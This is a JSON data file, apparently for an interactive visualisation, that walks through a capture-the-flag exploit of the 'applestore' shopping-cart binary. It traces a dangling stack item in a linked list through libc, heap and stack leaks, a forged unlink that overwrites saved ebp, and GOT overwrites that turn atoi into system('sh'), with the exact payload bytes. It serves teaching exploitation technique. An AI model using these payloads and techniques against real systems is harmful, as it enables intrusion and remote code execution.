@@ -1,0 +1,603 @@
+{
+  "chainLabel": "The list, as cart walks it from myCart",
+  "legend": [
+    ["write", "just written"],
+    ["read", "read or called"],
+    ["mark", "stack item still in the list"]
+  ],
+  "tagTones": { "buf": "warning" },
+  "sections": [
+    {
+      "title": ".got.plt and .bss, fixed addresses (no PIE)",
+      "rows": [
+        {
+          "key": "g28",
+          "label": "0x0804B028",
+          "value": "0xf7e79140",
+          "note": "<b>puts@got</b> (already resolved)"
+        },
+        {
+          "key": "g3c",
+          "label": "0x0804B03C",
+          "value": "0x08048556",
+          "note": "<b>asprintf@got</b> (lazy, still the PLT stub)"
+        },
+        {
+          "key": "g40",
+          "label": "0x0804B040",
+          "value": "0x08048566",
+          "note": "<b>atoi@got</b> (lazy)"
+        },
+        {
+          "key": "g44",
+          "label": "0x0804B044",
+          "value": "0x00000000",
+          "note": "data_start"
+        },
+        {
+          "key": "g5c",
+          "label": "0x0804B05C",
+          "value": "0x00000000",
+          "note": ".bss"
+        },
+        {
+          "key": "g64",
+          "label": "0x0804B064",
+          "value": "0x00000000",
+          "note": ".bss, just below myCart"
+        },
+        {
+          "key": "c68",
+          "label": "0x0804B068",
+          "value": "0x00000000",
+          "note": "<b>myCart.name</b> (dummy head)"
+        },
+        {
+          "key": "c6c",
+          "label": "0x0804B06C",
+          "value": "0x00000000",
+          "note": "myCart.price"
+        },
+        {
+          "key": "c70",
+          "label": "0x0804B070",
+          "value": "0x00000000",
+          "note": "<b>myCart.next</b>: empty list"
+        },
+        {
+          "key": "c74",
+          "label": "0x0804B074",
+          "value": "0x00000000",
+          "note": "myCart.prev (never used)"
+        },
+        {
+          "key": "c78",
+          "label": "0x0804B078",
+          "value": "0x00000000",
+          "note": "past myCart: zero"
+        }
+      ]
+    },
+    {
+      "title": "heap: 16-byte items, never freed",
+      "rows": [
+        { "key": "h10", "label": "0x0804C410" },
+        { "key": "h14", "label": "0x0804C414" },
+        { "key": "h18", "label": "0x0804C418" },
+        { "key": "h1c", "label": "0x0804C41C" },
+        { "key": "hg", "label": "…C428–C8A4" },
+        { "key": "ha8", "label": "0x0804C8A8" },
+        { "key": "hac", "label": "0x0804C8AC" },
+        { "key": "hb0", "label": "0x0804C8B0" },
+        { "key": "hb4", "label": "0x0804C8B4" }
+      ]
+    },
+    {
+      "title": "stack: the frame handler gives each menu call",
+      "rows": [
+        { "key": "s44", "label": "0xFFFFB644", "note": "ebp−0x24" },
+        { "key": "s48", "label": "0xFFFFB648", "note": "ebp−0x20" },
+        { "key": "s4c", "label": "0xFFFFB64C", "note": "ebp−0x1c" },
+        { "key": "s50", "label": "0xFFFFB650", "note": "ebp−0x18" },
+        { "key": "s54", "label": "0xFFFFB654", "note": "ebp−0x14" },
+        { "key": "s58", "label": "0xFFFFB658", "note": "ebp−0x10" },
+        { "key": "s5c", "label": "0xFFFFB65C", "note": "ebp−0xc" },
+        { "key": "sg", "label": "…B660–B664", "note": "ebp−0x8, ebp−0x4" },
+        { "key": "s68", "label": "0xFFFFB668", "note": "ebp: saved ebp" },
+        {
+          "key": "s6c",
+          "label": "0xFFFFB66C",
+          "note": "ebp+4: return address"
+        },
+        {
+          "key": "s84",
+          "label": "0xFFFFB684",
+          "note": "handler's buf at 0xFFFFB686"
+        }
+      ]
+    }
+  ],
+  "phases": [
+    {
+      "label": "Build the cart",
+      "tone": "info",
+      "steps": [
+        {
+          "label": "struct",
+          "title": "An item is a node in a doubly linked list",
+          "code": "struct item {\n  char        *name;    <b>// +0x0</b>\n  int          price;   <b>// +0x4</b>\n  struct item *next;    <b>// +0x8</b>\n  struct item *prev;    <b>// +0xc</b>\n};\nstruct item myCart;     <b>// 0x0804b068, a dummy head in .bss</b>",
+          "values": [
+            ["myCart", "0x0804b068"],
+            ["puts@got", "0x0804b028"]
+          ],
+          "body": "<code>add</code> mallocs a 16-byte item, asprintf's the device name into its own heap buffer, and <code>insert</code> walks from <code>myCart</code> to the tail to link it in. <code>cart</code>, <code>checkout</code> and <code>delete</code> all walk the same list through <code>next</code>.",
+          "note": "No PIE and partial RELRO: myCart and the GOT sit at fixed, writable addresses.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "NULL", "style": "plain" }
+          ],
+          "set": {}
+        },
+        {
+          "label": "add 1",
+          "title": "add(1): malloc the item, asprintf the name, insert at the tail",
+          "code": "item = malloc(0x10)                     <b>; 0x0804c410</b>\nasprintf(&amp;item->name, \"%s\", \"iPhone 6\")  <b>; 0x0804c490</b>\nitem->price = 199\ninsert(item)        <b>; tail->next = item; item->prev = tail</b>",
+          "values": [
+            ["item", "0x0804c410", true],
+            ["name", "0x0804c490"]
+          ],
+          "body": "The struct is at <code>0x0804C410</code>; asprintf makes a separate heap string for the name at <code>0x0804C490</code>. <code>insert</code> follows <code>next</code> until it finds NULL. The list was empty, so the tail is <code>myCart</code> itself.",
+          "note": "The first menu choices also resolved asprintf and atoi in the GOT (quiet rows).",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c410" },
+            { "label": "NULL", "style": "plain" }
+          ],
+          "set": {
+            "c70": ["0x0804c410", "<b>myCart.next</b> → item #1"],
+            "h10": ["0x0804c490", "#1 <b>name</b> → \"iPhone 6\""],
+            "h14": ["0x000000c7", "#1 price = 199"],
+            "h18": ["0x00000000", "#1 <b>next</b> = NULL (tail)"],
+            "h1c": ["0x0804b068", "#1 prev = &amp;myCart"],
+            "g3c": ["0xf7e630a0", "<b>asprintf@got</b> (resolved)", true],
+            "g40": ["0xf7e47050", "<b>atoi@got</b> (resolved)", true]
+          }
+        },
+        {
+          "label": "26 items",
+          "title": "26 items: exactly $7174",
+          "code": " 6 × iPhone 6       $199 = 1194\n20 × iPhone 6 Plus  $299 = 5980\n                    total = <b>7174 = 0x1c06</b>",
+          "values": [
+            ["items", "26"],
+            ["total", "0x1c06", true]
+          ],
+          "body": "<code>checkout</code> has a hidden bonus: if the cart total is exactly <b>$7174</b>, it adds an \"iPhone 8\" for $1. Six iPhone 6 and twenty iPhone 6 Plus hit that number. The list is now 26 heap items long.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c410" },
+            { "label": "#2", "sub": "0x0804c428" },
+            { "label": "…", "style": "plain" },
+            { "label": "#26", "sub": "0x0804c8a8" },
+            { "label": "NULL", "style": "plain" }
+          ],
+          "set": {
+            "h18": ["0x0804c428", "#1 <b>next</b> → #2"],
+            "hg": ["24 × 16 B", "items #2–#25"],
+            "ha8": ["0x0804c8c0", "#26 name → \"iPhone 6 Plus\""],
+            "hac": ["0x0000012b", "#26 price = 299"],
+            "hb0": ["0x00000000", "#26 <b>next</b> = NULL (tail)"],
+            "hb4": ["0x0804c890", "#26 prev → #25"]
+          }
+        },
+        {
+          "label": "checkout",
+          "title": "checkout links a local variable into the global list",
+          "code": "if (total == 7174) {\n  puts(\"*: iPhone 8 - $1\");\n  asprintf(&amp;item.name, \"%s\", \"iPhone 8\");\n  item.price = 1;          <b>; item is a local at ebp-0x20</b>\n  insert(&amp;item);          <em>; 0xffffb648 goes into myCart</em>\n}",
+          "values": [
+            ["ebp", "0xffffb668"],
+            ["&amp;item", "0xffffb648", true]
+          ],
+          "body": "Here is the bug. The bonus item is not malloc'd. It is a local struct in <code>checkout</code>'s frame at <code>ebp−0x20 = 0xFFFFB648</code>, and <code>insert</code> stores that stack address in item #26's <code>next</code>. Nobody initialises <code>item.next</code>, so it holds stale stack data, but nothing reads it yet.",
+          "note": "checkout then prints \"Total: $7175\" and returns. The list still points into its frame.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c410" },
+            { "label": "…", "style": "plain" },
+            { "label": "#26", "sub": "0x0804c8a8" },
+            { "label": "#27", "sub": "0xffffb648", "tone": "info" },
+            { "label": "?", "sub": "0xffffb686", "style": "dashed" }
+          ],
+          "set": {
+            "hb0": ["0xffffb648", "#26 <b>next</b> → the <b>stack</b>"],
+            "s44": ["0x00000001", "ebp−0x24 · checkout local", true],
+            "s48": ["0x0804c8d8", "<b>item.name</b> → \"iPhone 8\""],
+            "s4c": ["0x00000001", "<b>item.price</b> = 1"],
+            "s50": ["0xffffb686", "<b>item.next</b>: never set, stale"],
+            "s54": ["0x0804c8a8", "<b>item.prev</b> → #26"],
+            "s58": ["0x0000000a", "stale", true],
+            "s5c": ["0x54d44d00", "<b>canary</b>", true],
+            "sg": ["2 dwords", "saved regs, padding", true],
+            "s68": ["0xffffb6a8", "<b>saved ebp</b> (handler's)", true],
+            "s6c": ["0x08048c54", "<b>return</b> → handler (checkout)", true],
+            "s84": [
+              "0x0a35d918",
+              "handler's buf: \"5\\n\" in the high half",
+              true
+            ]
+          },
+          "tags": { "s68": "ebp" }
+        },
+        {
+          "label": "dangling",
+          "title": "checkout returns: item #27 dangles",
+          "values": [
+            ["#26 next", "0xffffb648", true],
+            ["[0xffffb648]", "0x00000015", true]
+          ],
+          "body": "Back at the menu, <code>handler</code> calls <code>printf</code>, <code>my_read</code> and <code>read</code>, and they reuse the same stack. Item #27 is now whatever they left behind: its <code>name</code> is <code>0x15</code>, the length argument <code>my_read</code> passes to <code>read</code>. Ask for the cart now and <code>printf(\"%s\", 0x15)</code> segfaults.",
+          "note": "Every function handler calls gets this same frame, with ebp = 0xFFFFB668. That is what makes the next steps work.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c410" },
+            { "label": "…", "style": "plain" },
+            { "label": "#26", "sub": "0x0804c8a8" },
+            {
+              "label": "#27",
+              "sub": "0xffffb648",
+              "tone": "info",
+              "style": "dashed"
+            },
+            { "label": "?", "sub": "0xf7fcad60", "style": "dashed" }
+          ],
+          "set": {
+            "s44": [
+              "0xffffb686",
+              "ebp−0x24 · now my_read's buf argument",
+              true
+            ],
+            "s48": [
+              "0x00000015",
+              "item.name = 0x15, read's length argument",
+              true
+            ],
+            "s4c": ["0xf7e63046", "item.price = stale libc pointer", true],
+            "s50": ["0xf7fcad60", "item.next = stdout's FILE", true],
+            "s54": ["0x0804904b", "item.prev = the \"> \" string", true],
+            "s58": ["0xf7e7733b", "stale", true],
+            "s5c": ["0x00000000", "ebp−0xc · stale", true],
+            "s6c": ["0x08048c10", "return into handler (from my_read)", true],
+            "s68": ["0xffffb6a8", "<b>saved ebp</b> (handler's)", true],
+            "s84": ["0x0a35d918", "handler's buf: \"5\\n\"", true]
+          },
+          "mark": ["hb0", "s48", "s4c", "s50", "s54"],
+          "tags": { "s68": "ebp" }
+        }
+      ]
+    },
+    {
+      "label": "Leak",
+      "tone": "danger",
+      "steps": [
+        {
+          "label": "cart",
+          "title": "cart(): the answer buffer sits on item #27",
+          "code": "my_read(ebp-0x22, 0x15);\nif (buf[0] == 'y') { walk the list and print it }\n\nsend b\"y\\0\" + p32(puts@got) + p32(1)\n     + p32(0x0804b070) + p32(1)",
+          "values": [
+            ["buf", "0xffffb646"],
+            ["item #27", "0xffffb648"]
+          ],
+          "body": "<code>cart</code> is called from the same place as <code>checkout</code>, so <code>ebp = 0xFFFFB668</code> again. Its answer buffer starts at <code>ebp−0x22</code>, two bytes below the item. <code>\"y\\0\"</code> passes the check, and the next 16 bytes become item #27's four fields.",
+          "note": "The fake next points at myCart+8, so the walk continues into .bss instead of into garbage.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c410" },
+            { "label": "…", "style": "plain" },
+            { "label": "#26", "sub": "0x0804c8a8" },
+            { "label": "#27", "sub": "0xffffb648", "tone": "danger" },
+            { "label": "#28", "sub": "0x0804b070", "tone": "warning" },
+            { "label": "NULL", "style": "plain" }
+          ],
+          "set": {
+            "s44": ["0x0079b686", "<b>buf[0–1]</b> = \"y\\0\" (high half)"],
+            "s48": ["0x0804b028", "fake <b>name</b> = puts@got"],
+            "s4c": ["0x00000001", "fake price"],
+            "s50": ["0x0804b070", "fake <b>next</b> = &amp;myCart.next"],
+            "s54": ["0x00000001", "fake prev (unused)"],
+            "s58": ["0x0000000a", "buf[18] = \"\\n\", then NUL"],
+            "s5c": ["0x54d44d00", "<b>canary</b> (cart's own), intact", true],
+            "s6c": ["0x08048c4d", "<b>return</b> → handler (cart)", true],
+            "s84": ["0x0a34d918", "handler's buf: \"4\\n\"", true]
+          },
+          "tags": { "s68": "ebp", "s44": "buf" }
+        },
+        {
+          "label": "libc",
+          "title": "Item 27: printf(\"%s\", puts@got) leaks libc",
+          "code": "printf(\"%d: %s - $%d\\n\", 27, 0x0804b028, 1)\n→ 27: 40 91 e7 f7 16 85 04 08 26 85 04 08 … - $1",
+          "values": [
+            ["puts", "0xf7e79140", true],
+            ["libc base", "0xf7e1a000", true],
+            ["system", "0xf7e54940", true]
+          ],
+          "body": "<code>%s</code> prints the bytes at <code>puts@got</code> up to the first zero. The first four are the resolved address of <code>puts</code>. Subtract its offset in libc, <code>0x5f140</code>, to get the libc base.",
+          "note": "printf keeps going through the next GOT entries until the zero at 0x0804B044. The exploit keeps only four bytes.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c410" },
+            { "label": "…", "style": "plain" },
+            { "label": "#26", "sub": "0x0804c8a8" },
+            { "label": "#27", "sub": "0xffffb648", "tone": "danger" },
+            { "label": "#28", "sub": "0x0804b070", "tone": "warning" },
+            { "label": "NULL", "style": "plain" }
+          ],
+          "set": {},
+          "read": ["s48", "g28"],
+          "tags": { "s68": "ebp" }
+        },
+        {
+          "label": "heap",
+          "title": "Item 28: a fake item at &myCart.next leaks the heap",
+          "code": "item #28 at 0x0804b070\n  name  = [0x0804b070] = 0x0804c410   <b>; &amp;item #1</b>\n  price = [0x0804b074] = 0\n  next  = [0x0804b078] = 0            <b>; walk ends</b>\n→ 28: 90 c4 04 08 c7 - $0",
+          "values": [
+            ["leak", "0x0804c490", true],
+            ["heap base", "0x0804c000", true]
+          ],
+          "body": "Item #27's <code>next</code> is <code>0x0804B070</code>, so the walk reads <code>myCart+8</code> as item #28. Its name field is <code>myCart.next</code>, the address of item #1. <code>%s</code> prints the bytes there: item #1's name pointer, <code>0x0804C490</code>. Its next field is zero, so the walk ends cleanly.",
+          "note": "0x…490 is item #1's name string; the struct itself is at 0x…410. Both offsets from the heap base are fixed.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c410" },
+            { "label": "…", "style": "plain" },
+            { "label": "#26", "sub": "0x0804c8a8" },
+            { "label": "#27", "sub": "0xffffb648", "tone": "danger" },
+            { "label": "#28", "sub": "0x0804b070", "tone": "warning" },
+            { "label": "NULL", "style": "plain" }
+          ],
+          "set": {},
+          "read": ["c70", "c74", "c78", "h10"],
+          "tags": { "s68": "ebp" }
+        },
+        {
+          "label": "stack",
+          "title": "cart again: name = &item26.next leaks the stack",
+          "code": "send b\"y\\0\" + p32(heap+0x8b0) + p32(1) + p32(0x0804b070) + p32(1)\n→ 27: 48 b6 ff ff 90 c8 04 08 - $1\n\nebp = 0xffffb648 + 0x20 = <b>0xffffb668</b>",
+          "values": [
+            ["leak", "0xffffb648", true],
+            ["ebp", "0xffffb668", true]
+          ],
+          "body": "Item #26's <code>next</code> field, at heap + <code>0x8B0</code>, still holds the address of the stack item. Use that field as the name and <code>%s</code> prints the pointer. The item sits at <code>ebp−0x20</code>, so add <code>0x20</code> to get the <code>ebp</code> of every menu call.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c410" },
+            { "label": "…", "style": "plain" },
+            { "label": "#26", "sub": "0x0804c8a8" },
+            { "label": "#27", "sub": "0xffffb648", "tone": "danger" },
+            { "label": "#28", "sub": "0x0804b070", "tone": "warning" },
+            { "label": "NULL", "style": "plain" }
+          ],
+          "set": { "s48": ["0x0804c8b0", "fake <b>name</b> = &amp;#26.next"] },
+          "read": ["hb0"],
+          "tags": { "s68": "ebp", "s44": "buf" }
+        }
+      ]
+    },
+    {
+      "label": "Unlink &amp; shell",
+      "tone": "success",
+      "steps": [
+        {
+          "label": "delete ×25",
+          "title": "delete(1) ×25: shrink the list to two",
+          "code": "25 × delete(\"1\")    <b>; unlink the head item each time</b>\nlist: myCart → #26 → 0xffffb648",
+          "values": [
+            ["items left", "2"],
+            ["stack item", "index 2", true]
+          ],
+          "body": "<code>delete</code> unlinks items but never frees them, so #1–#25 stay on the heap and just drop out of the list. What is left is #26 and the stack item, which is now item 2. The index is a single character, <code>\"2\"</code>, and its NUL at <code>buf[1]</code> ends the number right before the fake item starts.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c8a8" },
+            {
+              "label": "#2",
+              "sub": "0xffffb648",
+              "tone": "info",
+              "style": "dashed"
+            },
+            { "label": "?", "sub": "0xf7fcad60", "style": "dashed" }
+          ],
+          "set": {
+            "c70": ["0x0804c8a8", "<b>myCart.next</b> → #26"],
+            "hb4": ["0x0804b068", "#26 prev = &amp;myCart"],
+            "s44": [
+              "0xffffb686",
+              "ebp−0x24 · now my_read's buf argument",
+              true
+            ],
+            "s48": [
+              "0x00000015",
+              "item.name = 0x15, read's length argument",
+              true
+            ],
+            "s4c": ["0xf7e63046", "item.price = stale libc pointer", true],
+            "s50": ["0xf7fcad60", "item.next = stdout's FILE", true],
+            "s54": ["0x0804904b", "item.prev = the \"> \" string", true],
+            "s58": ["0xf7e7733b", "stale", true],
+            "s5c": ["0x00000000", "ebp−0xc · stale", true],
+            "s6c": ["0x08048c10", "return into handler (from my_read)", true],
+            "s84": ["0x0a33d918", "handler's buf: \"3\\n\"", true]
+          },
+          "mark": ["s48", "s4c", "s50", "s54"],
+          "dim": ["h10", "h14", "h18", "h1c", "hg"],
+          "tags": { "s68": "ebp" }
+        },
+        {
+          "label": "fake links",
+          "title": "delete(\"2\"): forge next and prev",
+          "code": "next = item->next;               <b>; 0xffffb65c</b>\nprev = item->prev;               <b>; 0x0804b05e</b>\nif (prev) prev->next = next;     <b>; [prev+8]   = next</b>\nif (next) next->prev = prev;     <b>; [next+0xc] = prev</b>",
+          "values": [
+            ["next", "0xffffb65c", true],
+            ["prev", "0x0804b05e", true]
+          ],
+          "body": "<code>delete</code> reads the index into the same <code>ebp−0x22</code> buffer, so the same 16 bytes rewrite item 2 again. It walks to item 2 and unlinks it with no sanity checks: two writes, each one storing a pointer into the other's memory.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c8a8" },
+            { "label": "#2", "sub": "0xffffb648", "tone": "danger" },
+            { "label": "next", "sub": "0xffffb65c", "style": "dashed" }
+          ],
+          "set": {
+            "s44": ["0x0032b686", "<b>buf[0–1]</b> = \"2\\0\""],
+            "s48": ["0x0804b028", "fake <b>name</b> = puts@got"],
+            "s4c": ["0x00000001", "fake price"],
+            "s50": ["0xffffb65c", "fake <b>next</b> = ebp − 0xc"],
+            "s54": ["0x0804b05e", "fake <b>prev</b> = asprintf@got + 0x22"],
+            "s58": ["0x0000000a", "buf[18] = \"\\n\", then NUL", true],
+            "s5c": ["0x54d44d00", "<b>canary</b> (delete's), intact", true],
+            "s6c": ["0x08048c46", "<b>return</b> → handler (delete)", true]
+          },
+          "tags": { "s68": "ebp", "s44": "buf" }
+        },
+        {
+          "label": "write 1",
+          "title": "Write 1: prev->next = next lands in .bss",
+          "code": "[0x0804b05e + 8] = 0xffffb65c    <b>; bytes 0x0804b066..69</b>",
+          "values": [
+            ["target", "0x0804b066"],
+            ["value", "0xffffb65c", true]
+          ],
+          "body": "The first write lands in <code>.bss</code>, two bytes below <code>myCart</code>, and spills into <code>myCart.name</code>. Nothing reads that field, because every walk starts at <code>myCart.next</code>. It only has to be writable, and it is.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c8a8" },
+            { "label": "#2", "sub": "0xffffb648", "tone": "danger" },
+            { "label": "next", "sub": "0xffffb65c", "style": "dashed" }
+          ],
+          "set": {
+            "g64": ["0xb65c0000", "bytes 66–67 = low half of 0xffffb65c"],
+            "c68": ["0x0000ffff", "<b>myCart.name</b>: high half (never read)"]
+          },
+          "tags": { "s68": "ebp" }
+        },
+        {
+          "label": "write 2",
+          "title": "Write 2: next->prev = prev overwrites saved ebp",
+          "code": "[0xffffb65c + 0xc] = [0xffffb668] = 0x0804b05e\nprintf(\"Remove %d:%s from your shopping cart.\\n\", 2, puts@got)",
+          "values": [
+            ["[ebp]", "0x0804b05e", true],
+            ["[ebp+4]", "0x08048c46 (intact)"]
+          ],
+          "body": "<code>next + 0xc</code> is <code>ebp</code>, where <code>delete</code> saved handler's frame pointer. The canary is lower, at <code>ebp−0xc</code>, so the stack check still passes. The <code>printf</code> that follows prints item 2's name. That is why the name is <code>puts@got</code>: any readable address keeps <code>%s</code> from crashing.",
+          "note": "The return address is untouched. This exploit never takes eip directly.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c8a8" },
+            { "label": "#2", "sub": "0xffffb648", "tone": "danger" },
+            { "label": "next", "sub": "0xffffb65c", "style": "dashed" }
+          ],
+          "set": {
+            "s68": ["0x0804b05e", "<b>saved ebp</b> ← asprintf@got + 0x22"]
+          },
+          "read": ["s48"],
+          "tags": { "s68": "ebp" }
+        },
+        {
+          "label": "leave",
+          "title": "leave; ret: handler continues with ebp = 0x0804B05E",
+          "code": "leave                 <b>; esp = ebp; pop ebp → 0x0804b05e</b>\nret                   <b>; back to handler, esp still correct</b>\n\nlea eax,[ebp-0x22]    <b>; 0x0804b05e - 0x22 = 0x0804b03c</b>\ncall my_read          <b>; read(0, 0x0804b03c, 0x15)</b>",
+          "values": [
+            ["ebp", "0x0804b05e", true],
+            ["menu buf", "0x0804b03c", true]
+          ],
+          "body": "<code>delete</code>'s epilogue pops the forged value into <code>ebp</code> and returns normally. <code>esp</code> is still right, so <code>handler</code> keeps looping, but every local it addresses through <code>ebp</code> is now in the GOT. Its menu buffer at <code>ebp−0x22</code> is <code>asprintf@got</code>.",
+          "note": "Confirmed in /proc/&lt;pid&gt;/syscall while the process waits at the prompt: read(0, 0x804b03c, 0x15).",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c8a8" },
+            {
+              "label": "#2",
+              "sub": "0xffffb648",
+              "tone": "info",
+              "style": "dashed"
+            },
+            { "label": "?", "sub": "0xf7fcad60", "style": "dashed" }
+          ],
+          "set": {
+            "g5c": ["0x00000000", "<b>ebp = 0x0804B05E</b>, 2 bytes in"],
+            "s44": ["0x0804b03c", "my_read's buf argument = asprintf@got"],
+            "s48": [
+              "0x00000015",
+              "item.name = 0x15, read's length argument",
+              true
+            ],
+            "s4c": ["0xf7e63046", "item.price = stale libc pointer", true],
+            "s50": ["0xf7fcad60", "item.next = stdout's FILE", true],
+            "s54": ["0x0804904b", "item.prev = the \"> \" string", true],
+            "s58": ["0xf7e7733b", "stale", true],
+            "s5c": ["0x00000000", "ebp−0xc · stale", true],
+            "s6c": ["0x08048c10", "return into handler (from my_read)", true],
+            "s68": [
+              "0x0804b05e",
+              "my_read's saved ebp = handler's forged ebp",
+              true
+            ]
+          },
+          "read": ["s68"],
+          "mark": ["s48", "s4c", "s50", "s54"],
+          "tags": { "g5c": "ebp", "g3c": "buf" }
+        },
+        {
+          "label": "GOT write",
+          "title": "Send \"sh\\0\\0\" + system as the menu choice",
+          "code": "send b\"sh\\0\\0\" + p32(0xf7e54940)\n\n0x0804b03c  73 68 00 00   <b>asprintf@got = \"sh\"</b>\n0x0804b040  40 49 e5 f7   <b>atoi@got = system</b>\n0x0804b044  0a 00",
+          "values": [
+            ["asprintf@got", "\"sh\"", true],
+            ["atoi@got", "0xf7e54940", true]
+          ],
+          "body": "The menu answer is 9 bytes with the newline. The first four overwrite <code>asprintf@got</code>, which is never called again, and spell <code>\"sh\"</code>. The next four put <code>system</code> into <code>atoi@got</code>.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c8a8" },
+            {
+              "label": "#2",
+              "sub": "0xffffb648",
+              "tone": "info",
+              "style": "dashed"
+            },
+            { "label": "?", "sub": "0xf7fcad60", "style": "dashed" }
+          ],
+          "set": {
+            "g3c": ["0x00006873", "<b>asprintf@got</b> = \"sh\\0\\0\""],
+            "g40": ["0xf7e54940", "<b>atoi@got</b> = system"],
+            "g44": ["0x0000000a", "\"\\n\" + my_read's NUL"]
+          },
+          "tags": { "g5c": "ebp", "g3c": "buf" }
+        },
+        {
+          "label": "shell",
+          "title": "atoi(buf) runs system(\"sh\")",
+          "code": "lea eax,[ebp-0x22]    <b>; 0x0804b03c</b>\nmov [esp],eax\ncall atoi@plt         <b>; jmp [0x0804b040] = system</b>\n→ system(\"sh\")\n$ ",
+          "values": [
+            ["eip", "system", true],
+            ["arg", "0x0804b03c = \"sh\""]
+          ],
+          "body": "<code>handler</code> passes its buffer to <code>atoi</code> to parse the menu choice. <code>atoi@plt</code> jumps through the GOT to <code>system</code>, and the buffer is the string <code>\"sh\"</code>. Shell. Remotely the exploit then sends <code>cat /home/applestore/flag</code>.",
+          "note": "handler's own canary is now read from ebp−0xc = 0x0804B052, but handler loops forever and never reaches its check.",
+          "chain": [
+            { "label": "myCart", "sub": "0x0804b068" },
+            { "label": "#1", "sub": "0x0804c8a8" },
+            {
+              "label": "#2",
+              "sub": "0xffffb648",
+              "tone": "info",
+              "style": "dashed"
+            },
+            { "label": "?", "sub": "0xf7fcad60", "style": "dashed" }
+          ],
+          "set": {},
+          "read": ["g3c", "g40"],
+          "tags": { "g5c": "ebp", "g3c": "buf" }
+        }
+      ]
+    }
+  ]
+}
